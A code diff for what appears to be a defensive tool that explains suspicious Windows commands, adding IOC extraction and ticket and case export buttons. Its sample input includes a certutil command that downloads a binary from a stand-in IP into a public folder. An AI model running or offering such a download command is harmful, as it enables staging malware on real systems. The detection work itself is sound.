@@ -1,5 +1,6 @@
 import { explainCommands } from "../lib/lolbins.js";
-import { $, copyButton, empty, h, live, pill } from "../ui.js";
+import { extractIocs } from "../lib/ioc.js";
+import { $, attackTag, caseButton, copyButton, empty, h, live, pill, sendToMenu, ticketButton } from "../ui.js";
 
 const SAMPLES = {
   download: String.raw`certutil.exe -urlcache -split -f http://203.0.113.45/update.bin C:\Users\Public\update.exe
@@ -40,12 +41,21 @@ function asText(r) {
     .join("\n\n");
 }
 
+function ticket(r, raw) {
+  const iocs = extractIocs(raw);
+  return {
+    summary: summary(r),
+    findings: r.findings.map((f) => ({ severity: f.severity, title: `${f.binary}: ${f.title}`, detail: f.match.length > 200 ? `${f.match.slice(0, 200)}…` : f.match, attack: f.attack ?? undefined })),
+    iocs: ["url", "ipv4", "domain", "sha256", "sha1", "md5"].flatMap((type) => (iocs[type] ?? []).map((value) => ({ type, value }))),
+  };
+}
+
 function lineCard(l, i) {
   const sorted = [...l.findings].sort((a, b) => SEV[a.severity] - SEV[b.severity]);
   return h(
     "div.panel",
     {},
-    h("h2", {}, `Line ${i + 1}`),
+    h("div.toolbar.top", {}, h("h2", {}, `Line ${i + 1}`), h("span.spacer"), sendToMenu(l.line, "command")),
     h("pre.big-output.scroll", {}, l.line),
     sorted.length
       ? h(
@@ -65,7 +75,7 @@ function lineCard(l, i) {
                   h("td", {}, pill(f.severity)),
                   h("td.mono", {}, f.binary),
                   h("td", {}, h("strong", {}, f.title), h("br"), f.explanation, h("br"), h("code.mono", {}, f.match.length > 160 ? `${f.match.slice(0, 160)}…` : f.match)),
-                  h("td.mono", {}, f.attack ? h("a", { href: `https://attack.mitre.org/techniques/${f.attack.replace(".", "/")}/`, target: "_blank", rel: "noopener noreferrer" }, f.attack) : "–"),
+                  h("td.mono", {}, f.attack ? attackTag(f.attack) : "–", " ", caseButton(() => ({ kind: "finding", severity: f.severity, title: f.title, detail: f.match, attack: f.attack ?? undefined }))),
                 ),
               ),
             ),
@@ -92,7 +102,7 @@ function render() {
   }
   const r = explainCommands(raw);
   $("#results").replaceChildren(
-    h("div.toolbar.top", {}, h("p.hint", {}, summary(r)), h("span.spacer"), copyButton(() => asText(r), "Copy findings")),
+    h("div.toolbar.top", {}, h("p.hint", {}, summary(r)), h("span.spacer"), ticketButton(() => ticket(r, raw)), copyButton(() => asText(r), "Copy findings")),
     ...r.lines.map(lineCard),
   );
 }
